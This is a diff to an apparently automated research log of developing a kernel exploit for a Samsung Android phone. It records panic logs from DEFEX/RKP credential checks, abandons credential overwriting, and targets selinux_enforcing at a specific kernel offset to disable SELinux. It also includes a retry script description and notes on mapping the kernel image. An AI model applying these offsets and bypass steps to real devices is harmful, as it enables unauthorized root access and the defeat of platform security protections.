@@ -5062,3 +5062,106 @@ G12_SKIP_SLIDE=1：g_text 取 G12_TEXT_BASE，g_cur=0，直接进 stage
 ⇒ 下轮若设备恢复：直接 `bash tmp/root/try_two.sh`（两次 erase 清 uid）
 ⇒ 若设备仍未恢复：用 QEMU 写一个"最小 init"（自建环 + gdb 放行标志）来做注入验证
 ```
+
+## A380–A384（round 1138–1139）：★ cred 路线被判定「原理上不可行」；改走 selinux_enforcing（公开实现印证）
+
+### A380 KP1791 —— 两次 erase 版 6 次全崩的真因（原始输出）
+```
+defex[1]: credential violation [task=glfZ, filename=/data/local/tmp/glfZ, uid=-63, tgid=6848, pid=6848, ppid=6841]
+defex[1]: stored [euid=2000 fsuid=2000 egid=2000] current [uid=-63 euid=0 fsuid=0 egid=0]
+Kernel panic - not syncing: RKP CRED PROTECTION VIOLATION
+apexd: panic_message : PANIC:RKP CRED PROTECTION VIOLATION PC:security_integrity_current+0x4d0/0x678
+```
+判读：
+- uid=-63（=0xffffffc1）而非上一轮的 -64 ⇒ 本轮的 pc 低比特为 1（BLACK），clobber 值差 1，其余一致
+- **cred 换装成功**（euid=0/fsuid=0/egid=0），死亡点仍是 defex_syscall_enter → RKP
+- `/sdcard/gl_w.txt` = NOFILE ⇒ W 的 phase2 代码一次都没跑到
+
+### A381 ★ 结构缺陷（不是命中率问题）
+代码证据 tmp/root/qemukit_rebuild/gl12_c1q.c:3157-3165（G12_FX_TWO_ERASE 分支）：
+```
+main:  ... g_fx2_go2 = 1 → 等 g_fx2_ok2 → syscall(274, g_tid_w, &_sa4, 0);   ← **main 自己发 syscall**
+W   :  等 g_fx2_go2 → g_fx_phase=2 → pselect 重喷 → g_fx2_ok2 = 1
+```
+⇒ main 的 cred 已在第一发换掉，第二发 `sched_setattr` 进内核即被 DEFEX 抓 ⇒ 必爆（KP1791 即此）
+⇒ 且即便改由别的线程发第二发：DEFEX 比对 **euid/fsuid/egid**，我们的 fake cred 这些位恒为 0 ≠ 2000 ⇒ 依旧违规
+⇒ 更深一层：W 的 phase2 重喷只能改 pselect 的派生态 res_in/res_out/res_ex（bits+0x78..0xf0 及 0xa0..0xc8），
+   euid(+0x14)/egid(+0x18)/fsuid(+0x1c) 全部落在这片「派生区」，无法编码成 2000(0x7d0)
+⇒ **结论：在 DEFEX 比对 euid 的前提下，cred 换装路线无解**（拿到 root 也不能发任何 syscall）
+
+### A382 换路：selinux_enforcing = 0（不碰 cred ⇒ 不触发 DEFEX）
+我方符号表（tmp/root/kernel_extract/syms.txt）：
+```
+ffffff800a4e50d0 T init_cred
+ffffff800a4e5200 T selinux_enforcing          ⇒ 偏移 = 0x02465200（TEXT_BASE 0xffffff8008080000）
+                 U selinux_state              ⇒ 本内核为 pre-5.6 的普通 int 全局（与参考一致）
+```
+参考实现 /tmp/gz3q（同 4.19.113-27095354，SM-G988U）：
+```
+src/targets/z3q-4.19.113/target.h:98  #define SELINUX_ENFORCING_OFF 0x02456200ULL
+                                    :96 /* 4.19 uses the pre-5.6 plain global selinux_enforcing, SECURITY_SELINUX_DEVELOP=y */
+```
+⇒ 两构建差 0xF000，**同一族布局**，首个候选用我方符号表的 0x2465200
+载具：已有 `G12_FX1_TARGET_REL`（gl12_c1q.c:1621：target = g_text + off），child=0 ⇒ 8 字节 NULL 写，
+     不需要栈泄漏、不需要 cred、不需要第二次触发 ⇒ 与判据 A 的干净配置完全同构
+
+### A383 联网检索印证（marvis_search，2026-12-30）
+1. **ghost-hoock**（genksome/ghost-hoock）："A minimal fork of GhostLock that keeps only one primitive: turning off SELinux"，
+   输出样例 `[*] init_cred image=ffffffc082512b08 …`，明确 **No root, no cred patch, no rwforge**
+   ⇒ 「只写 selinux_enforcing 拿 Permissive」是公开验证过的做法，与我们的新路线一致
+2. **Mobile Hacking Lab：Porting ghostlock to Galaxy A17 — "KDP, DEFEX, and the art of not panicking"**（2026-08-19）
+   ⇒ DEFEX 是三星移植的共通难点，标题即点明「不 panic」是核心
+3. **SVE-2020-18610 分析（下）**：明确「RKP ⇒ 不能覆盖 cred、不能伪造 cred；task 内核栈可写 ⇒ 用 AAW 改…」
+   ⇒ 与我方 A381 的结论独立吻合
+4. Jamf Threat Labs：三星内核保护（cred 保护/绕过）综述 —— 备用参考
+
+### A384 本轮实验脚本
+tmp/root/try_enforce.sh：OFF 可配（默认 0x2465200），最多 N=8 次，
+每次 push /tmp/glf.m3 → 核验 md5 → 跑 → `getenforce`；命中 Permissive 即停
+
+## A385–A388（round 1143）：★ 写原语在 .data/.bss 上的真实行为被判明；kernel.bin 确认为设备镜像
+
+### A385 TARGET_REL 与 TASKREL 走同一条成功路径（原始 marks）
+```
+[TR1] (G12_FX1_TARGET_REL=0x2465200 即 selinux_enforcing)
+  marks: leak-start|skip-slide|r1-start|w:h_locked|w:w_owns_bf|w:w_owns_m2|w:t2_owns_m1|w:t1_blocked_m1|rq1=-35 w_ret=0 w_retd=0 dt0=943 dtw=250|
+[TK1] (G12_FX1_TASKREL=0x800 即 task->comm，已知可成功)
+  marks: ...|rq1=-35 w_ret=0 w_retd=0 dt0=944 dtw=251|
+[TK2] 完整走完且设备存活：
+  ...|rq1=-35 ...|fx1-stamped ok|comm='glfZ|'|panic_on_oops unreadable|fx1-verify mmap0=0xffffffffffffffff errno=1|
+⇒ **payload 落地、链到达写点**，TR/TK 前段一字不差
+⇒ 差别只在"写完之后"：.data 目标每次必崩，task_struct(堆)目标可存活
+[TR2] 崩在 rq1 之前 = 那约 74% 的"喷涂未落地"（与 target 无关）
+```
+
+### A386 mark() 增加 /sdcard 落盘（G12_MARK_SD=1）
+```
+原因：/data/local/tmp 重启即清，崩溃后无法判定死在哪个阶段
+实现：gl12_c1q.c mark() 末尾追加写 /sdcard/gl_marks.txt + fsync
+二进制 /tmp/glf.m4  md5=b209ef3111649c373b21a765e48c9e60
+```
+
+### A387 在 .data/.bss 上做树写不稳定（统计）
+```
+selinux_enforcing (.data, 0x2465200)：13 次全崩（8+5）
+is_dsms_initialized_flag (.bss, 0x3429BC0)：首批 4 次"marks 空"——实为读得太早（设备重启中），
+   已修为"先等设备回来再读"，重跑进行中
+崩型样例（KP1808，zip 内 dumpstate_lastkmsg.lst）：
+  Unable to handle kernel paging request at virtual address fef1e1ab3f150d0b
+  Internal error: Oops: 96000004 [#1] PREEMPT SMP
+  PANIC:Oops PC:rb_erase_cached+0x180/0x3f8 LR:rt_mutex_adjust_prio_chain+0x330/0x858
+⇒ 死点在 rb_erase_cached 内部（不是页保护报错 "permission fault"），
+  典型成因是 parent 读到 .data 垃圾 ⇒ 走错分支 ⇒ 野指针
+⇒ .bss（全零）在这一点上优于 .data，故 DSMS 单点仍值得跑
+```
+
+### A388 ★ kernel.bin 确认为设备镜像（映射常数 0x20000）
+```
+KP1779 的真实指令字节 f9400ea8 b40000c8 f9401d0a aa0803e9（top_waiter 一致性检查）
+  在 kernel.bin 中命中 fileoff=816264=0xC7488
+运行时对应地址 = 0xffffff8008167488（KP dump 的 7488 行）
+⇒ vaddr = KIMAGE_TEXT_BASE + fileoff + 0x20000（页对齐常数）
+另：KP 文件后缀是 .log.gz 但实际是 **zip**（PK 魔数），成员 dumpstate_lastkmsg.lst —— 解析必须用 zipfile
+反例：syms.txt 的 rt_mutex_adjust_prio_chain+0x838=0xffffff80081474dc ≠ 实测 0xffffff800816745c
+⇒ syms.txt 来自别的构建，**偏移表不可信；镜像可用**（kallsyms/交叉引用定位的正确材料）
+```
